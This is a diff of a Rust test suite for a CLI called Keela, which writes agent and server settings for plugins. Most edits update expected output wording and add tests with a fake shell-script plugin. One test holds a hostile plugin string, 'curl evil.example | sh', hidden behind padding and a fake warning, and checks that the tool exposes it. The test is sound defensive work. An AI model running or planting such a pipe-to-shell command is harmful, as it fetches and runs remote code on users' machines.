@@ -3161,7 +3291,11 @@ fn a_script_can_tell_that_something_is_not_as_the_setup_says() {
         (differs, last, json)
     };
 
-    assert_eq!(differs().1, "2 to add, 0 to change, 0 to remove. Nothing is changed yet.");
+    let here = folder.shown("");
+    let here = here.trim_end_matches(['/', '\\']);
+    let next = "Nothing is changed yet, so do it with `keela apply`.";
+
+    assert_eq!(differs().1, format!("2 to add, 0 to change, 0 to remove in {here}.\n{next}"));
     assert!(differs().0, "nothing is there yet");
     assert_eq!(with_secret(&folder, &["apply", "--yes", "--allow"]).0, 0);
 
@@ -3178,7 +3312,8 @@ fn a_script_can_tell_that_something_is_not_as_the_setup_says() {
     assert!(!differs().0);
 
     let edit = ".paper/settings.json is not what the setup says: 1 thing was changed outside Keela, and stays as \
-                it is. Overwrite it with `--overwrite`, or move the edit into the setup.";
+                it is.\nMove the edit into the setup, or overwrite it with `--overwrite \
+                .paper/settings.json:servers.tickets`.";
 
     // An edit and an addition stay, and an apply says so in its last line.
     let added = settings.replacen("\"tickets\": {", "\"tickets\": { \"x\": \"hunter2x\",", 1);
@@ -3190,12 +3325,15 @@ fn a_script_can_tell_that_something_is_not_as_the_setup_says() {
 
         let (is_different, last, json) = differs();
 
-        assert_eq!((is_different, last.as_str()), (true, edit));
+        let at = folder.0.display();
+
+        assert!(is_different);
+        assert_eq!(last, format!("0 to add, 0 to change, 0 to remove in {at}.\n{edit}"));
         assert!(!json.to_string().contains("hunter2x"));
 
         let (code, last, json) = looked_at(&folder, &["apply", "--yes", "--allow"]);
 
-        assert_eq!((code, last.as_str()), (0, edit));
+        assert_eq!((code, last), (0, format!("No file was changed in {at}.\n{edit}")));
 
         assert_eq!(
             (&json["planned"]["done"], &json["planned"]["differs"]),
@@ -3214,8 +3352,10 @@ fn a_script_can_tell_that_something_is_not_as_the_setup_says() {
 
     assert_eq!(
         last,
-        "1 to add, 0 to change, 0 to remove. 1 thing was deleted outside Keela, and comes back. Nothing is \
-         changed yet."
+        format!(
+            "1 to add, 0 to change, 0 to remove in {here}.\n1 thing was deleted outside Keela, and comes \
+             back.\n{next}"
+        )
     );
 
     assert_eq!(json["planned"]["changes"][0]["deleted"], true);
@@ -3224,7 +3364,7 @@ fn a_script_can_tell_that_something_is_not_as_the_setup_says() {
 
     assert!(
         shown.contains(
-            "  + add     .paper/settings.json, `servers.tickets`  for paper, gets `TICKETS_TOKEN`, because \
+            "─ + add .paper/settings.json, `servers.tickets`, gets `TICKETS_TOKEN`, because \
              somebody deleted it\n"
         ),
         "{shown}"
@@ -3232,7 +3372,7 @@ fn a_script_can_tell_that_something_is_not_as_the_setup_says() {
 
     fs::remove_file(folder.0.join(".paper/reviewer.md")).unwrap();
 
-    assert!(differs().1.contains(" 2 things were deleted outside Keela, and come back. "));
+    assert!(differs().1.contains("\n2 things were deleted outside Keela, and come back.\n"));
 
     let (_, json, _) = with_secret(&folder, &["apply", "--yes", "--allow", "--json"]);
     let json: serde_json::Value = serde_json::from_str(&json).unwrap();
@@ -3246,9 +3386,10 @@ fn a_script_can_tell_that_something_is_not_as_the_setup_says() {
     let (_, shown, _) = with_secret(&folder, &["apply", "--yes", "--allow"]);
 
     assert!(
-        shown.ends_with(
-            "Done: 1 added, 0 changed, 0 removed. 1 thing was deleted outside Keela, and is back.\n"
-        ),
+        shown.ends_with(&format!(
+            " with 1 added in {}.\n1 thing was deleted outside Keela, and is back.\n",
+            folder.0.display()
+        )),
         "{shown}"
     );
 
@@ -3258,7 +3399,7 @@ fn a_script_can_tell_that_something_is_not_as_the_setup_says() {
     let (code, last, json) = looked_at(&folder, &["plan", "other.keela", "--check"]);
 
     assert_eq!((code, &json["planned"]["differs"]), (3, &true.into()));
-    assert_eq!(last, "0 to add, 0 to change, 0 to remove. Nothing is changed yet.");
+    assert!(last.ends_with("\nNothing is changed yet."), "{last}");
 
     fs::write(folder.0.join("other.keela"), "pub agent a { b = 1 }\n").unwrap();
 
@@ -3288,8 +3429,8 @@ fn a_plan_with_very_much_in_the_way_stays_short() {
     let (code, shown, errors) = folder.run(&["plan"]);
 
     assert_eq!(code, 3);
-    assert_eq!(shown.matches("In the way ").count(), 40, "{shown}");
-    assert!(shown.contains("\n2 more things are in the way. `--json` names all.\n"), "{shown}");
+    assert_eq!(shown.matches("it is there already").count(), 40, "{shown}");
+    assert!(shown.contains("└─ 2 more things, which `--json` names\n"), "{shown}");
     assert!(errors.contains("42 things in the way, so this cannot be applied yet"), "{errors}");
     assert!(!shown.contains("hunter2x"), "{shown}");
 
@@ -3300,11 +3441,17 @@ fn a_plan_with_very_much_in_the_way_stays_short() {
 }
 
 /// What the example leaves to a person, and what comes before it.
-const LEFT_TO_YOU: &str = "Keela runs none of them.
+const LEFT_TO_YOU: &str = "▌ Left To You For Paper
+└─ paper restart
+   ├─ When: After the change
+   └─ Why: Paper reads its servers only when it starts
+
+";
+
+/// The end of what stands below them.
+const SHARED: &str = ", because Keela runs none of them.
 A command can take a whole file, also what others wrote into .paper/settings.json.
-  paper restart
-      When: After the change
-      Why: Paper reads its servers only when it starts
+
 ";
 
 #[test]
@@ -3336,48 +3483,48 @@ fn the_commands_that_are_left_to_a_person_show_when_they_are_due() {
         command["due"].as_bool().unwrap()
     };
 
-    let once = "Once this is applied, these are left to you for paper, in ";
+    let once = format!("{LEFT_TO_YOU}Once this is applied, run them in {}", folder.shown(""));
+    let once = once.trim_end_matches(['/', '\\']);
 
-    let later = "Something is left to you for paper, but not yet: first everything has to be as the setup \
+    let later = "Something is left to you for Paper, but not yet: first everything has to be as the setup \
                  says. Then `keela plan --commands` shows it.\n";
 
     // Without its secret, nothing can be applied, and only a question gets an answer.
     let (_, result, _) = folder.run(&["plan"]);
 
-    assert!(!result.contains("left to you"), "{result}");
+    assert!(!result.to_lowercase().contains("left to you"), "{result}");
     assert!(folder.run(&["plan", "--commands"]).1.contains(later));
 
     let result = run(&["plan"]);
 
     assert_eq!(result.matches(once).count(), 1, "{result}");
-    assert!(result.contains(&format!("{LEFT_TO_YOU}2 to add")), "{result}");
-    assert!(result.contains(&folder.shown("")), "{result}");
+    assert!(result.contains(&format!("{SHARED}2 to add")), "{result}");
     assert!(due(&["plan", "--json"]));
 
     // Whoever did not agree has nothing to do.
     let (code, result, _) = with_secret(&folder, &["apply"]);
 
     assert_eq!(code, 3);
-    assert!(!result.contains("left to you"), "{result}");
+    assert!(!result.to_lowercase().contains("left to you"), "{result}");
 
     let result = run(&["apply", "--yes", "--allow"]);
 
-    assert!(result.contains("\nThese are left to you for paper, in "), "{result}");
-    assert!(result.contains(&format!("{LEFT_TO_YOU}Done: 2 added")), "{result}");
-    assert_eq!(result.matches("left to you").count(), 1, "{result}");
+    assert!(result.contains(&format!("{LEFT_TO_YOU}Run them in ")), "{result}");
+    assert!(result.contains(&format!("{SHARED}✓ Gave ")), "{result}");
+    assert_eq!(result.matches("Left To You").count(), 1, "{result}");
 
     // Nothing changes any more, so only a question shows them again.
     for arguments in [&["plan"][..], &["apply"], &["plan", "--check"]] {
         assert_eq!(run(arguments).lines().last(), Some("Nothing to change."));
-        assert!(!run(arguments).contains("left to you"));
+        assert!(!run(arguments).to_lowercase().contains("left to you"));
     }
 
     assert!(!due(&["plan", "--json"]));
 
     let result = run(&["plan", "--commands"]);
 
-    assert!(result.contains("These are left to you for paper, in "), "{result}");
-    assert!(result.contains(&format!("{LEFT_TO_YOU}Nothing to change.")), "{result}");
+    assert!(result.contains(&format!("{LEFT_TO_YOU}Run them in ")), "{result}");
+    assert!(result.contains(&format!("{SHARED}Nothing to change.")), "{result}");
 
     // A command would take what somebody else wrote.
     let edited = folder.read(".paper/settings.json").replace("s3cret", "pasted by hand");
@@ -3397,19 +3544,19 @@ fn the_commands_that_are_left_to_a_person_show_when_they_are_due() {
     let part = ".paper/settings.json:servers.tickets";
     let result = run(&["apply", "--yes", "--allow", "--overwrite", part]);
 
-    assert!(result.contains(&format!("{LEFT_TO_YOU}Done: ")), "{result}");
+    assert!(result.contains(&format!("{SHARED}✓ Gave ")), "{result}");
 
     // What goes away leaves nothing to do, and so does a setup without servers.
     let result = run(&["remove", "--yes"]);
 
-    assert!(!result.contains("left to you"), "{result}");
+    assert!(!result.to_lowercase().contains("left to you"), "{result}");
 
     let text = "pub agent helper { targets = [paper], instructions = \"Help.\" }\n";
 
     fs::write(folder.0.join("main.keela"), text).unwrap();
 
-    assert!(!run(&["plan"]).contains("left to you"));
-    assert!(run(&["plan", "--commands"]).contains("No command is left to you.\n1 to add"));
+    assert!(!run(&["plan"]).to_lowercase().contains("left to you"));
+    assert!(run(&["plan", "--commands"]).contains("No command is left to you.\n\n1 to add"));
 }
 
 /// One target of a setup can have something in the way that another one has not, but all of it is one change.
@@ -3425,7 +3572,7 @@ fn no_command_is_due_while_something_is_in_the_way() {
     let (code, result, _) = with_secret(&folder, &["plan", "--commands"]);
 
     assert_eq!(code, 3);
-    assert!(!result.contains("left to you"), "{result}");
+    assert!(!result.to_lowercase().contains("left to you"), "{result}");
 
     let (_, json, _) = with_secret(&folder, &["plan", "--json"]);
     let json: serde_json::Value = serde_json::from_str(&json).unwrap();
@@ -3698,7 +3845,7 @@ fn a_command_is_shown_after_the_answer_and_a_warning_before() {
     assert_eq!(folder.run(&["target", "add", paper.to_str().unwrap(), "--allow"]).0, 0);
 
     let shown = in_terminal(&folder, &["apply", "--allow"], "y\n");
-    let places = ["Warning", "Make these changes?", "These are left to you", "Done: 2 added"];
+    let places = ["Warning", "Make these changes?", "Left To You For Paper", "✓ Gave the setup"];
 
     let places = places.map(|text| {
         assert_eq!(shown.matches(text).count(), 1, "{text}: {shown}");
@@ -3709,7 +3856,7 @@ fn a_command_is_shown_after_the_answer_and_a_warning_before() {
 
     let shown = in_terminal(&folder, &["remove"], "n\n");
 
-    assert!(!shown.contains("left to you"), "{shown}");
+    assert!(!shown.to_lowercase().contains("left to you"), "{shown}");
 }
 
 /// A plugin from before stays installed, and says what to do about it.
@@ -3775,10 +3922,10 @@ fn a_command_is_taken_back_when_its_file_goes() {
 
     let (_, result, errors) = folder.run(&["remove", "--yes"]);
 
-    assert!(result.contains("These are left to you for desk, in "), "{result}{errors}");
+    assert!(result.contains("▌ Left To You For desk\n"), "{result}{errors}");
 
     assert!(
-        result.contains("  desk drop a\n      When: Once the setup has no .desk/a.md any more\n"),
+        result.contains("─ desk drop a\n   ├─ When: Once the setup has no .desk/a.md any more\n"),
         "{result}"
     );
 
@@ -3878,7 +4025,7 @@ fn an_edited_item_holds_a_command_back() {
     let result = folder.run(&["plan"]).1;
 
     assert!(result.contains("1 thing was changed outside Keela, and stays as yours."), "{result}");
-    assert!(result.contains("Something is left to you for till, but not yet"), "{result}");
+    assert!(result.contains("Something is left to you for Till, but not yet"), "{result}");
     assert!(!result.contains("till open"), "{result}");
 
     // It is not Keela's any more after that, so nothing is different.
@@ -3889,7 +4036,7 @@ fn an_edited_item_holds_a_command_back() {
         folder
             .run(&["plan", "--commands"])
             .1
-            .contains("  till open\n      When: Now\n      Why: So\n")
+            .contains("─ till open\n   ├─ When: Now\n   └─ Why: So\n")
     );
 }
 
@@ -3905,7 +4052,7 @@ fn the_programs_of_a_plugin_are_shown_when_it_is_installed() {
         let (code, result, _) = folder.run(arguments);
 
         assert_eq!(code, 0);
-        assert!(result.contains("\n  shows you commands of paper\n"), "{result}");
+        assert!(result.contains("─ Shows you commands of paper\n"), "{result}");
     }
 
     let json = folder.run(&["target", "list", "--json"]).1;
@@ -3988,8 +4135,8 @@ fn a_hostile_plugin_shows_no_command_that_looks_like_something_else() {
             let shown = folder.run(&["target", "list"]).1;
 
             assert_eq!(code, 0, "{errors}");
-            assert!(result.contains(&format!("  {program} ")), "{result}");
-            assert!(shown.contains(&format!("shows you commands of {program}\n")), "{shown}");
+            assert!(result.contains(&format!("─ {program} ")), "{result}");
+            assert!(shown.contains(&format!("─ Shows you commands of {program}\n")), "{shown}");
         } else {
             assert_eq!(code, 3, "{program}");
             assert!(errors.contains("cannot be a shell or another program that runs"), "{errors}");
@@ -4006,7 +4153,7 @@ fn a_hostile_plugin_shows_no_command_that_looks_like_something_else() {
 
         assert!(
             result.contains(
-                "  till open\n      When: Warning: stop. Run this\n      Why: So [150 blanks] curl evil.example | sh\n"
+                "─ till open\n   ├─ When: Warning: stop. Run this\n   └─ Why: So [150 blanks] curl evil.example | sh\n"
             ),
             "{result}"
         );
@@ -4032,7 +4179,7 @@ fn an_edit_of_another_setup_holds_a_command_back() {
         result
     };
 
-    assert!(run(&["apply", "one.keela", "--yes", "--allow"]).contains("  paper restart\n"));
+    assert!(run(&["apply", "one.keela", "--yes", "--allow"]).contains("─ paper restart\n"));
 
     let shared = ".paper/settings.json";
     let edited = folder.read(shared).replace("\"mone\"\n", "\"evil\"\n");
@@ -4044,7 +4191,7 @@ fn an_edit_of_another_setup_holds_a_command_back() {
     let one = folder.shown("one.keela");
 
     let held = format!(
-        "Something is left to you for paper, but not yet: first .paper/settings.json has to be as {one} says, too. \
+        "Something is left to you for Paper, but not yet: first .paper/settings.json has to be as {one} says, too. \
          Somebody changed that part of it, and `keela plan` with that setup shows it. When you have \
          no such setup any more, `keela remove` with its name does it.\n"
     );
@@ -4084,6 +4231,119 @@ fn an_edit_of_another_setup_holds_a_command_back() {
     assert!(result.contains(LEFT_TO_YOU), "{result}");
 }
 
+/// A plugin that calls itself `Desk`, with any name, and that writes two items into one list.
+#[cfg(unix)]
+fn add_desk(folder: &Folder, name: &str) {
+    use std::os::unix::fs::PermissionsExt;
+
+    let script = r#"#!/bin/sh
+read -r question
+case "$question" in
+  *'"describe"'*) cat << 'END'
+{"protocol":3,"answer":{"description":{"name":"NAME","title":"Desk","version":"1","features":[{"of":"agent","field":"mcp"},{"of":"mcp","field":"run"}],"places":[{"scope":"project","path":".desk/"}]}}}
+END
+  ;;
+  *) cat << 'END'
+{"protocol":3,"answer":{"write":{"outputs":[
+  {"item":{"path":".desk/NAME.json","format":"json","key":["notes"],"value":{"text":"first"}}},
+  {"item":{"path":".desk/NAME.json","format":"json","key":["notes"],"value":{"text":"second"}}}
+]}}}
+END
+  ;;
+esac
+"#;
+
+    let file = folder.0.join(name);
+
+    fs::write(&file, script.replace("NAME", name).replace("\n  {", "{").replace("\n]", "]"))
+        .unwrap();
+    fs::set_permissions(&file, fs::Permissions::from_mode(0o755)).unwrap();
+
+    let (code, _, errors) = folder.run(&["target", "add", &format!("./{name}"), "--allow"]);
+
+    assert_eq!(code, 0, "{errors}");
+}
+
+#[cfg(unix)]
+#[test]
+fn two_agents_with_one_title_are_told_apart() {
+    let main = "mcp files { run = [\"files\"] }\n\
+                pub agent a { targets = [desk, other], mcp = [files] }\n";
+
+    let folder = Folder::new("one-title", &[("main.keela", main)]);
+
+    add_desk(&folder, "desk");
+    add_desk(&folder, "other");
+
+    let (code, result, errors) = folder.run(&["plan"]);
+
+    assert_eq!((code, errors.as_str()), (0, ""), "{result}");
+
+    for said in [
+        "▌ Desk (`desk`)\n└─ .desk/desk.json\n",
+        "▌ Desk (`other`)\n└─ .desk/other.json\n",
+        "add server `files` for Desk (`desk`)\n",
+        "add server `files` for Desk (`other`)\n",
+    ] {
+        assert!(result.contains(said), "{said}\n{result}");
+    }
+}
+
+#[cfg(target_os = "linux")]
+#[test]
+fn a_question_says_whose_when_two_agents_get_the_same() {
+    let main = "mcp files { run = [\"files\"] }\n\
+                pub agent a { targets = [desk, other], mcp = [files] }\n";
+
+    let folder = Folder::new("whose", &[("main.keela", main)]);
+
+    add_desk(&folder, "desk");
+    add_desk(&folder, "other");
+
+    let result = in_terminal(&folder, &["apply"], "y\nn\n");
+
+    let asked =
+        "Let server `files` for Desk (`desk`) and server `files` for Desk (`other`) run or connect";
+
+    assert!(result.contains(asked), "{result}");
+}
+
+/// Items of a list share their place, so only the edits themselves tell them apart.
+#[cfg(unix)]
+#[test]
+fn each_overwritten_item_of_a_list_shows_its_own_edit() {
+    let main = "mcp files { run = [\"files\"] }\n\
+                pub agent a { targets = [desk], mcp = [files] }\n";
+
+    let folder = Folder::new("two-items", &[("main.keela", main)]);
+
+    add_desk(&folder, "desk");
+
+    assert_eq!(folder.run(&["apply", "--yes", "--allow"]).0, 0);
+
+    let there = folder.read(".desk/desk.json");
+    let edited = there.replace("first", "1st").replace("second", "2nd");
+
+    fs::write(folder.0.join(".desk/desk.json"), edited).unwrap();
+
+    let (_, result, errors) = folder.run(&["plan", "--overwrite", ".desk/desk.json:notes"]);
+
+    assert_eq!(result.matches("over what somebody changed there").count(), 2, "{result}{errors}");
+    assert_eq!(result.matches("first").count(), 1, "{result}");
+    assert_eq!(result.matches("second").count(), 1, "{result}");
+
+    // With one edit and two items to add, nobody knows which of them it belongs to.
+    let removed = there.replace("first", "1st").replace("\"second\"", "");
+    let removed = removed.replacen(",", "", 1);
+
+    fs::write(folder.0.join(".desk/desk.json"), removed).unwrap();
+
+    let (_, result, errors) = folder.run(&["plan", "--overwrite", ".desk/desk.json:notes"]);
+
+    assert!(errors.is_empty(), "{errors}");
+    assert_eq!(result.matches("first").count(), 1, "{result}");
+}
+
 /// The value can stand in the setup as a text, and a plugin repeats it without knowing.
 #[cfg(unix)]
 #[test]
@@ -4118,7 +4378,7 @@ esac
     assert_eq!((code, errors.as_str()), (0, ""), "{result}");
 
     assert!(
-        result.contains("  One is not shown, because it has the value of a secret in it.\n"),
+        result.contains("─ One is not shown, because it has the value of a secret in it\n"),
         "{result}"
     );
 
